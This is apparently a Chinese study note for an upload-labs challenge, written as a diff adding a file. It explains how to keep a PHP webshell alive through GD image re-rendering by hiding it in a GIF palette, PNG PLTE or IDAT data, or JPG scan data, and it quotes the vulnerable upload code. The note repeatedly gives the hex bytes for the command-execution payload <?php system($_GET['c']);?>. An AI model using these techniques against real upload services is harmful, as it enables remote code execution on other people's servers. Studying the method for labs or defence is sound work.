@@ -1,0 +1,167 @@
+https://www.cnblogs.com/1ink/p/15115240.html
+
+什么是二次渲染
+目前很多网站都会对用户上传的图片再次压缩、裁剪等渲染操作（如PHP中的imagecreatefromjpeg()等函数），所以普通的图片马都难逃被渲染的悲剧。
+绕过
+GIF
+渲染前后的两张 GIF，没有发生变化的数据块部分直接插入 Webshell 即可
+PNG
+PNG 没有 GIF 那么简单，需要将数据写入到 PLTE 数据块 或者 IDAT 数据块
+JPG
+JPG 需要使用脚本将数据插入到特定的数据块，而且可能会不成功，所以需要多次尝试 
+
+格式	      代码放在哪	           稳定性	           原理
+GIF	          全局颜色表 GCT	       高	               GD 解码成调色板，重新编码时保留实际使用的颜色
+PNG（PLTE）	   调色板 PLTE 块	       高	               索引色 PNG 的像素存颜色索引，颜色在 PLTE；GD 重新编码会保留被使用的颜色
+PNG（IDAT）	   zlib 压缩后的像素数据里	中/依赖环境	         预先构造像素，让 zlib 输出流里出现 PHP 字节，重新压缩后仍出现
+JPG	           SOS 附近/扫描数据边界	低，需反复试	     JPEG 没有调色板，只能利用解码器对多余字节的容错
+
+$is_upload = false;
+$msg = null;
+if (isset($_POST['submit'])){
+    // 获得上传文件的基本信息，文件名，类型，大小，临时文件路径
+    $filename = $_FILES['upload_file']['name'];
+    $filetype = $_FILES['upload_file']['type'];
+    $tmpname = $_FILES['upload_file']['tmp_name'];
+
+    $target_path=UPLOAD_PATH.'/'.basename($filename);
+
+    // 获得上传文件的扩展名
+    $fileext= substr(strrchr($filename,"."),1);
+
+    //判断文件后缀与类型，合法才进行上传操作
+    if(($fileext == "jpg") && ($filetype=="image/jpeg")){
+        if(move_uploaded_file($tmpname,$target_path)){
+            //使用上传的图片生成新的图片
+            $im = imagecreatefromjpeg($target_path);
+
+            if($im == false){
+                $msg = "该文件不是jpg格式的图片！";
+                @unlink($target_path);
+            }else{
+                //给新图片指定文件名
+                srand(time());
+                $newfilename = strval(rand()).".jpg";
+                //显示二次渲染后的图片（使用用户上传图片生成的新图片）
+                $img_path = UPLOAD_PATH.'/'.$newfilename;
+                imagejpeg($im,$img_path);
+                @unlink($target_path);
+                $is_upload = true;
+            }
+        } else {
+            $msg = "上传出错！";
+        }
+
+    }else{
+        $msg = "只允许上传后缀为.jpg|.png|.gif的图片文件！";
+    }
+}
+1.basename($filename)返回路径中的文件名,假设命名为upload/1.php,经过函数处理为:1.php
+
+2.将文件路径位置赋值给target_path
+
+3.获取文件后缀名$fileext
+
+4.如果后缀名符合白名单,就移动到上传路径
+
+5.然后使用imagecreatefromjpeg()函数,从target_path路径的那个文件生成一个新的文件
+
+6.srand(time());已经废弃了,使用rand就行
+
+7.strval() 函数获取rand()的字符串值,然后重命名一个新文件名$newfilename
+
+8.指定一个新文件的位置$img_path
+
+9.imagejpeg将渲染的图像生成到指定路径$img_path,生成图片
+
+10.删除target_path路径的文件
+
+GIF 二次渲染的核心
+GIF 是一种带调色板的索引色图片格式，像素里存的不是具体 RGB，而是颜色表的下标。GD 渲染时会把颜色表解码成 RGB 颜色，重新编码时再写回颜色表。因此，只要把 PHP 字节拆成 RGB 颜色放进调色板，并让每个颜色都被像素实际使用，这些字节就能在二次渲染后保留下来。
+
+将上传前后图片下载后，使用010Editer观察哪些没变，可以将其改成木马上传
+
+“渲染前后没变的地方可以改”只是一个筛选候选区域的信号，不是真正原因。
+真正原因是：那部分字节表示的是 GD 会解码、并且会重新写回的图像信息
+
+上传 GIF
+  ↓
+imagecreatefromgif()   解码 GIF → 内存中的图像
+  ↓
+imagegif()             重新编码成新 GIF
+  ↓
+删除原始文件
+最后写回去的，是调色板 + 像素索引重新序列化后结果
+
+修改调色板通常可以，因为GD重新编码都需要根据调色板，一般会被保留下来
+
+PGN 有三种彩色模式：
+
+color type = 2：真彩色 RGB，直接存每个像素的 RGB
+color type = 6：真彩色 + Alpha（RGBA）
+color type = 3：索引色，像素里只存“颜色索引”，真正的颜色值放在 PLTE 里
+pass16使用最后一个
+PLTE 里每 3 个字节就是一个颜色的 R G B。把 9 个颜色改成下面 27 字节：
+
+3C 3F 70 | 68 70 20 | 73 79 73 | 74 65 6D | 28 24 5F |
+47 45 54 | 5B 27 63 | 27 5D 29 | 3B 3F 3E
+拼起来正好是：
+
+<?php system($_GET['c']);?>
+
+GD 解码 PNG 时会把 PLTE 读成调色板数组，只要这 9 个颜色被像素实际使用，重新 imagepng() 时 GD 会把这 9 个 RGB 值重新写回新的 PLTE，所以 PHP 代码就保留下来了。
+
+1. PLTE 调色板做法（推荐，稳定）
+
+PNG 由多个 chunk（数据块）组成：
+89 50 4E 47 0D 0A 1A 0A    PNG 签名（8 字节）
+长度(4) + "IHDR"(4) + 数据 + CRC(4)
+长度(4) + "PLTE"(4) + 数据 + CRC(4)
+长度(4) + "IDAT"(4) + 数据 + CRC(4)
+长度(4) + "IEND"(4) + 数据 + CRC(4)
+
+IHDR 的 color type = 3 才是索引色 PNG
+索引色 PNG 的像素存的是颜色编号，真正的 RGB 颜色在 PLTE
+PLTE 每 3 字节表示一个颜色
+PLTE 颜色数量不能超过 $2^{\text{bit depth}}$，且长度必须是 3 的倍数
+修改 PLTE 后必须重算 CRC：CRC32("PLTE" + PLTE数据)
+
+9 个颜色正好 27 字节：
+3C 3F 70 | 68 70 20 | 73 79 73 | 74 65 6D | 28 24 5F |
+47 45 54 | 5B 27 63 | 27 5D 29 | 3B 3F 3E
+也就是：
+<?php system($_GET['c']);?>
+
+JPG
+在 010 Editor 中找 SOS 标记
+打开 1.jpg，搜索十六进制：
+
+FF DA
+通常开头会有 SOI：
+
+FF D8
+然后是一堆 marker：
+
+FF E0  APP0
+FF DB  DQT
+FF C0  SOF0
+FF C4  DHT
+FF DA  SOS ← 扫描数据开始
+找到 FF DA 后，它后面 2 个字节是长度，大端序：
+
+FF DA 00 0C ...
+00 0C = 12（包含长度字段本身）
+SOS 头总长度 = FF DA(2 字节) + 0x000C(12 字节) = 14 字节
+所以扫描数据起点：
+
+SOS 地址 + 2 + 长度
+例如 FF DA 在偏移 0x123 且长度为 0x000C，扫描数据起点就是：
+
+0x123 + 2 + 12 = 0x131
+
+在扫描数据起点插入 payload
+插入完整 PHP 代码，例如：
+3C 3F 70 68 70 20 73 79 73 74 65 6D 28 24 5F
+47 45 54 5B 27 63 27 5D 29 3B 3F 3E
+对应：
+<?php system($_GET['c']);?>
